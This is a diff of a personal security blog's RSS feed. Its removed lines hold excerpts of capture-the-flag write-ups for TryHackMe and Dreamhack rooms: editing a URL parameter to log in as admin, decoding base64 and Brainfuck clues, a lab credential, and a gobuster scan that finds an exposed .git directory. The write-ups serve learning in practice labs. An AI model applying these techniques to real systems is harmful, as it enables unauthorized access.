+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/dreamhack---file-download-1/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/dreamhack--ex-reg-ex/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/dreamhack--ex-reg-ex/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/dreamhack--image-storage/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/dreamhack--image-storage/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/dreamhack--phpreg/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/dreamhack--phpreg/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/el-bandito/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/el-bandito/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/hacksmarted---incognito-trave/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/hacksmarted---incognito-trave/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/hacksmarter---arasaka/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/hacksmarter---arasaka/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/hammer/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/hammer/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/http-browser-desync/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/http-browser-desync/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/jackpot/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/jackpot/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/lofi/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/lofi/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/loocking-glass/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/loocking-glass/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/mango---dreamhack/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/mango---dreamhack/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/martiniad---hacksmarter/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/martiniad---hacksmarter/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/mp3/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/mp3/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
       <link>https://novaclearnscyber.github.io/blog/posts/neighbour/</link>
-      <pubDate>Thu, 22 Oct 2026 11:11:39 +0000</pubDate>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
       <guid>https://novaclearnscyber.github.io/blog/posts/neighbour/</guid>
       
-      <description>&lt;p&gt;link: &lt;a href=&#34;https://tryhackme.com/room/neighbour&#34;&gt;https://tryhackme.com/room/neighbour&lt;/a&gt;&lt;br&gt;
-desc :&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;Check out our new cloud service, Authentication Anywhere -- log in from anywhere you would like! Users can enter their username and password, for a totally secure login process! You definitely wouldn&amp;#39;t be able to find any secrets that other people have in their profile, right?
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;the shortest challenge i ever seen&lt;/p&gt;
-&lt;p&gt;log in as guest using username guest and password guest&lt;br&gt;
-observe the url , .php file with &lt;code&gt;user = guest&lt;/code&gt;&lt;br&gt;
-change guest do admin in url&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>WWBuddy</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/wwbuddy/</link>
-      <pubDate>Thu, 22 Oct 2026 09:31:27 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/wwbuddy/</guid>
-      
-      <description>&lt;p&gt;link:https://tryhackme.com/room/wwbuddy&lt;br&gt;
-Desc:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;World wide buddy is a site for making friends, but it&amp;#39;s still unfinished and it has some security flaws.
-
-Deploy the machine and find the flags hidden in the room!
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;scanning the machine with nmap we see that only basic ports are opened (22 and 80) nothing interesting&lt;/p&gt;
-&lt;p&gt;looking around the site we see that it is a messaging client for different users , where every user has a assigned uid , i tried to break into , trying to decode the structure of the uid but i didn&amp;rsquo;t had any success.&lt;br&gt;
-uid structure :&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>The Blob Blog</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/the-blob-blog/</link>
-      <pubDate>Tue, 20 Oct 2026 12:00:46 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/the-blob-blog/</guid>
-      
-      <description>&lt;p&gt;link:https://tryhackme.com/room/theblobblog&lt;/p&gt;
-&lt;p&gt;basic ubuntu sever running :&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261020080519.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;huge base64 encoding in the source code&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261020081217.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code class=&#34;language-base64&#34; data-lang=&#34;base64&#34;&gt;&amp;lt;!--
-K1stLS0+Kys8XT4rLisrK1stPisrKys8XT4uLS0tLisrKysrKysrKy4tWy0+KysrKys8XT4tLisrKytbLT4rKzxdPisuLVstPisrKys8XT4uLS1bLT4rKysrPF0+LS4tWy0+KysrPF0+LS4tLVstLS0+KzxdPi0tLitbLS0tLT4rPF0+KysrLlstPisrKzxdPisuLVstPisrKzxdPi4tWy0tLT4rKzxdPisuLS0uLS0tLS0uWy0+KysrPF0+Li0tLS0tLS0tLS0tLS4rWy0tLS0tPis8XT4uLS1bLS0tPis8XT4uLVstLS0tPis8XT4rKy4rK1stPisrKzxdPi4rKysrKysrKysrKysuLS0tLS0tLS0tLi0tLS0uKysrKysrKysrLi0tLS0tLS0tLS0uLS1bLS0tPis8XT4tLS0uK1stLS0tPis8XT4rKysuWy0+KysrPF0+Ky4rKysrKysrKysrKysrLi0tLS0tLS0tLS0uLVstLS0+KzxdPi0uKysrK1stPisrPF0+Ky4tWy0+KysrKzxdPi4tLVstPisrKys8XT4tLi0tLS0tLS0tLisrKysrKy4tLS0tLS0tLS0uLS0tLS0tLS0uLVstLS0+KzxdPi0uWy0+KysrPF0+Ky4rKysrKysrKysrKy4rKysrKysrKysrKy4tWy0+KysrPF0+LS4rWy0tLT4rPF0+KysrLi0tLS0tLS4rWy0tLS0+KzxdPisrKy4tWy0tLT4rKzxdPisuKysrLisuLS0tLS0tLS0tLS0tLisrKysrKysrLi1bKys+LS0tPF0+Ky4rKysrK1stPisrKzxdPi4tLi1bLT4rKysrKzxdPi0uKytbLS0+KysrPF0+LlstLS0+Kys8XT4tLS4rKysrK1stPisrKzxdPi4tLS0tLS0tLS0uWy0tLT4rPF0+LS0uKysrKytbLT4rKys8XT4uKysrKysrLi0tLS5bLS0+KysrKys8XT4rKysuK1stLS0tLT4rPF0+Ky4tLS0tLS0tLS0uKysrKy4tLS4rLi0tLS0tLS4rKysrKysrKysrKysrLisrKy4rLitbLS0tLT4rPF0+KysrLitbLT4rKys8XT4rLisrKysrKysrKysrLi4rKysuKy4rWysrPi0tLTxdPi4rK1stLS0+Kys8XT4uLlstPisrPF0+Ky5bLS0tPis8XT4rLisrKysrKysrKysrLi1bLT4rKys8XT4tLitbLS0tPis8XT4rKysuLS0tLS0tLitbLS0tLT4rPF0+KysrLi1bLS0tPisrPF0+LS0uKysrKysrKy4rKysrKysuLS0uKysrK1stPisrKzxdPi5bLS0tPis8XT4tLS0tLitbLS0tLT4rPF0+KysrLlstLT4rKys8XT4rLi0tLS0tLi0tLS0tLS0tLS0tLS4tLS1bLT4rKysrPF0+Li0tLS0tLS0tLS0tLS4tLS0uKysrKysrKysrLi1bLT4rKysrKzxdPi0uKytbLS0+KysrPF0+Li0tLS0tLS0uLS0tLS0tLS0tLS0tLi0tLVstPisrKys8XT4uLS0tLS0tLS0tLS0tLi0tLS4rKysrKysrKysuLVstPisrKysrPF0+LS4tLS0tLVstPisrPF0+LS4tLVstLS0+Kys8XT4tLg==
---&amp;gt;
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;decoded it using cyberchef and it looks like brainfuck , a coding language made for trolling&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;+[---&amp;gt;++&amp;lt;]&amp;gt;+.+++[-&amp;gt;++++&amp;lt;]&amp;gt;.---.+++++++++.-[-&amp;gt;+++++&amp;lt;]&amp;gt;-.++++[-&amp;gt;++&amp;lt;]&amp;gt;+.-[-&amp;gt;++++&amp;lt;]&amp;gt;.--[-&amp;gt;++++&amp;lt;]&amp;gt;-.-[-&amp;gt;+++&amp;lt;]&amp;gt;-.--[---&amp;gt;+&amp;lt;]&amp;gt;--.+[----&amp;gt;+&amp;lt;]&amp;gt;+++.[-&amp;gt;+++&amp;lt;]&amp;gt;+.-[-&amp;gt;+++&amp;lt;]&amp;gt;.-[---&amp;gt;++&amp;lt;]&amp;gt;+.--.-----.[-&amp;gt;+++&amp;lt;]&amp;gt;.------------.+[-----&amp;gt;+&amp;lt;]&amp;gt;.--[---&amp;gt;+&amp;lt;]&amp;gt;.-[----&amp;gt;+&amp;lt;]&amp;gt;++.++[-&amp;gt;+++&amp;lt;]&amp;gt;.++++++++++++.---------.----.+++++++++.----------.--[---&amp;gt;+&amp;lt;]&amp;gt;---.+[----&amp;gt;+&amp;lt;]&amp;gt;+++.[-&amp;gt;+++&amp;lt;]&amp;gt;+.+++++++++++++.----------.-[---&amp;gt;+&amp;lt;]&amp;gt;-.++++[-&amp;gt;++&amp;lt;]&amp;gt;+.-[-&amp;gt;++++&amp;lt;]&amp;gt;.--[-&amp;gt;++++&amp;lt;]&amp;gt;-.--------.++++++.---------.--------.-[---&amp;gt;+&amp;lt;]&amp;gt;-.[-&amp;gt;+++&amp;lt;]&amp;gt;+.+++++++++++.+++++++++++.-[-&amp;gt;+++&amp;lt;]&amp;gt;-.+[---&amp;gt;+&amp;lt;]&amp;gt;+++.------.+[----&amp;gt;+&amp;lt;]&amp;gt;+++.-[---&amp;gt;++&amp;lt;]&amp;gt;+.+++.+.------------.++++++++.-[++&amp;gt;---&amp;lt;]&amp;gt;+.+++++[-&amp;gt;+++&amp;lt;]&amp;gt;.-.-[-&amp;gt;+++++&amp;lt;]&amp;gt;-.++[--&amp;gt;+++&amp;lt;]&amp;gt;.[---&amp;gt;++&amp;lt;]&amp;gt;--.+++++[-&amp;gt;+++&amp;lt;]&amp;gt;.---------.[---&amp;gt;+&amp;lt;]&amp;gt;--.+++++[-&amp;gt;+++&amp;lt;]&amp;gt;.++++++.---.[--&amp;gt;+++++&amp;lt;]&amp;gt;+++.+[-----&amp;gt;+&amp;lt;]&amp;gt;+.---------.++++.--.+.------.+++++++++++++.+++.+.+[----&amp;gt;+&amp;lt;]&amp;gt;+++.+[-&amp;gt;+++&amp;lt;]&amp;gt;+.+++++++++++..+++.+.+[++&amp;gt;---&amp;lt;]&amp;gt;.++[---&amp;gt;++&amp;lt;]&amp;gt;..[-&amp;gt;++&amp;lt;]&amp;gt;+.[---&amp;gt;+&amp;lt;]&amp;gt;+.+++++++++++.-[-&amp;gt;+++&amp;lt;]&amp;gt;-.+[---&amp;gt;+&amp;lt;]&amp;gt;+++.------.+[----&amp;gt;+&amp;lt;]&amp;gt;+++.-[---&amp;gt;++&amp;lt;]&amp;gt;--.+++++++.++++++.--.++++[-&amp;gt;+++&amp;lt;]&amp;gt;.[---&amp;gt;+&amp;lt;]&amp;gt;----.+[----&amp;gt;+&amp;lt;]&amp;gt;+++.[--&amp;gt;+++&amp;lt;]&amp;gt;+.-----.------------.---[-&amp;gt;++++&amp;lt;]&amp;gt;.------------.---.+++++++++.-[-&amp;gt;+++++&amp;lt;]&amp;gt;-.++[--&amp;gt;+++&amp;lt;]&amp;gt;.-------.------------.---[-&amp;gt;++++&amp;lt;]&amp;gt;.------------.---.+++++++++.-[-&amp;gt;+++++&amp;lt;]&amp;gt;-.-----[-&amp;gt;++&amp;lt;]&amp;gt;-.--[---&amp;gt;++&amp;lt;]&amp;gt;-.
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;decoded it again using a random site and found this :&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;When I was a kid, my friends and I would always knock on 3 of our neighbors doors. Always houses 1, then 3, then 5!
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;135 is probably a code for later&lt;br&gt;
-there is also this password in the source code , probably also base64 encoded&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/blog-ul-meu/static/Pasted%20image%2020261020081601.png&#34; alt=&#34;&#34;&gt;
-its not base64 encoded&lt;br&gt;
-BOB:HcfP8J54AK4&lt;br&gt;
-we can decode BOB pass using base58&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>shell_basic</title>
+      <title></title>
       <link>https://novaclearnscyber.github.io/blog/posts/shell_basic/</link>
-      <pubDate>Fri, 16 Oct 2026 07:53:09 +0000</pubDate>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
       <guid>https://novaclearnscyber.github.io/blog/posts/shell_basic/</guid>
       
-      <description>&lt;p&gt;desc:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;The program that executes the entered shellcode is registered as a service and is working.
-
-Functions other than the main function prevent the use of execve and execveat system calls, and are functions that are not related to solving.
-
-The location and name of the flag file is /home/shell_basic/flag_name_is_loooooong.
-If you have trouble getting a feel for it, practice with the code below first!
-
-The flag format is DH{...} Is. You must also authenticate by including both DH{ and}.
-&lt;/code&gt;&lt;/pre&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>Towel on the Sunbed</title>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/the-blob-blog/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/the-blob-blog/</guid>
+      
+      <description></description>
+      
+    </item>
+    
+    <item>
+      <title></title>
       <link>https://novaclearnscyber.github.io/blog/posts/towel-on-the-sunbed/</link>
-      <pubDate>Tue, 13 Oct 2026 08:15:18 +0000</pubDate>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
       <guid>https://novaclearnscyber.github.io/blog/posts/towel-on-the-sunbed/</guid>
       
-      <description>&lt;p&gt;link:https://tryhackme.com/room/hh-towelonthesunbed-61271709&lt;br&gt;
-description :&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;🛎️ Concierge Briefing
-
-Ponzi found the resort&amp;#39;s wellness portal running a little side project called _Ponzi_ — a crypto rewards app, poolside edition. He set his towel down, claimed his daily reward, and went to reapply sunscreen. He came back to find the sunbed had been &amp;#34;claimed&amp;#34; three times over while he wasn&amp;#39;t looking.
-
-He&amp;#39;s convinced the app owes him a spot in the Whale Vault. The app disagrees, politely, once every 24 hours. Somewhere between his request and the server&amp;#39;s clock, there&amp;#39;s a gap wide enough to walk a whale through.
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;first scan&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>Room 404</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/room-404/</link>
-      <pubDate>Mon, 12 Oct 2026 09:32:23 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/room-404/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/what-your--name---thm/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/what-your--name---thm/</guid>
       
-      <description>&lt;p&gt;link: &lt;a href=&#34;https://tryhackme.com/room/hh-room404-804573bf&#34;&gt;https://tryhackme.com/room/hh-room404-804573bf&lt;/a&gt;&lt;br&gt;
-first scan :&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;┌──&lt;span style=&#34;color:#f92672&#34;&gt;(&lt;/span&gt;k㉿kali&lt;span style=&#34;color:#f92672&#34;&gt;)&lt;/span&gt;-&lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;~/Desktop&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;└─ gobuster dir -u http://&amp;lt;YOUR_IP&amp;gt;:8080 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/common.txt
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;===============================================================&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Gobuster v3.8.2
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;by OJ Reeves &lt;span style=&#34;color:#f92672&#34;&gt;(&lt;/span&gt;@TheColonial&lt;span style=&#34;color:#f92672&#34;&gt;)&lt;/span&gt; &amp;amp; Christian Mehlmauer &lt;span style=&#34;color:#f92672&#34;&gt;(&lt;/span&gt;@firefart&lt;span style=&#34;color:#f92672&#34;&gt;)&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;===============================================================&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;+&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt; Url:                     http://10.112.191.61:8080
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;+&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt; Method:                  GET
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;+&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt; Threads:                 &lt;span style=&#34;color:#ae81ff&#34;&gt;10&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;+&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt; Wordlist:                /usr/share/wordlists/SecLists/Discovery/Web-Content/common.txt
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;+&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt; Negative Status codes:   &lt;span style=&#34;color:#ae81ff&#34;&gt;404&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;+&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt; User Agent:              gobuster/3.8.2
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;+&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt; Timeout:                 10s
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;===============================================================&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Starting gobuster in directory enumeration mode
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;===============================================================&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;.git                 &lt;span style=&#34;color:#f92672&#34;&gt;(&lt;/span&gt;Status: 200&lt;span style=&#34;color:#f92672&#34;&gt;)&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;Size: 437&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;.git/HEAD            &lt;span style=&#34;color:#f92672&#34;&gt;(&lt;/span&gt;Status: 200&lt;span style=&#34;color:#f92672&#34;&gt;)&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;Size: 21&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;.git/config          &lt;span style=&#34;color:#f92672&#34;&gt;(&lt;/span&gt;Status: 200&lt;span style=&#34;color:#f92672&#34;&gt;)&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;Size: 92&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;.git/index           &lt;span style=&#34;color:#f92672&#34;&gt;(&lt;/span&gt;Status: 200&lt;span style=&#34;color:#f92672&#34;&gt;)&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;Size: 289&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;.git/logs/           &lt;span style=&#34;color:#f92672&#34;&gt;(&lt;/span&gt;Status: 200&lt;span style=&#34;color:#f92672&#34;&gt;)&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;[&lt;/span&gt;Size: 165&lt;span style=&#34;color:#f92672&#34;&gt;]&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Progress: &lt;span style=&#34;color:#ae81ff&#34;&gt;4751&lt;/span&gt; / &lt;span style=&#34;color:#ae81ff&#34;&gt;4751&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;(&lt;/span&gt;100.00%&lt;span style=&#34;color:#f92672&#34;&gt;)&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;===============================================================&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Finished
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;===============================================================&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;interesting .git exposed , use git-dump to investigate it&lt;br&gt;
-to install git-dump use this &lt;a href=&#34;https://github.com/arthaud/git-dumper&#34;&gt;repo&lt;/a&gt;&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>MrRobot</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/mrrobot/</link>
-      <pubDate>Fri, 09 Oct 2026 13:02:41 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/mrrobot/</guid>
+      <title></title>
+      <link>https://novaclearnscyber.github.io/blog/posts/writeup/</link>
+      <pubDate>Mon, 01 Jan 0001 00:00:00 +0000</pubDate>
+      <guid>https://novaclearnscyber.github.io/blog/posts/writeup/</guid>
       
-      <description>&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260205055009.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-The first nmap scan shows that all 1000 ports on the host are in an ignored status.&lt;br&gt;
-After a Google search I found out that using &lt;code&gt;-sT&lt;/code&gt; can bypass this easily:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260205055956.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Basic ports open, let&amp;rsquo;s try to visit the website:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260205060021.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-After a very cool animation, this is what we see.&lt;br&gt;
-I tried &lt;code&gt;prepare&lt;/code&gt; and a cool cinematic rolled up; nothing too interesting in there. Let&amp;rsquo;s try &lt;code&gt;question&lt;/code&gt;:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260205060331.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Just some pictures appeared on the screen; I think this whole site is just some promotional content from the TV series.&lt;/p&gt;</description>
+      <description></description>
       
     </item>
     
     <item>
-      <title>Attacktive Directory</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/attacktive-directory/</link>
-      <pubDate>Fri, 09 Oct 2026 13:01:45 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/attacktive-directory/</guid>
-      
-      <description>&lt;h3 id=&#34;setup&#34;&gt;Setup&lt;/h3&gt;
-&lt;p&gt;Just follow the Impacket installation guide.&lt;br&gt;
-Note: For &lt;code&gt;pip3 install -r /opt/impacket/requirements.txt&lt;/code&gt;, I used:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;python3 -m venv .venv
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;source .venv/bin/activate
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;python3 -m pip install -r requirements.txt
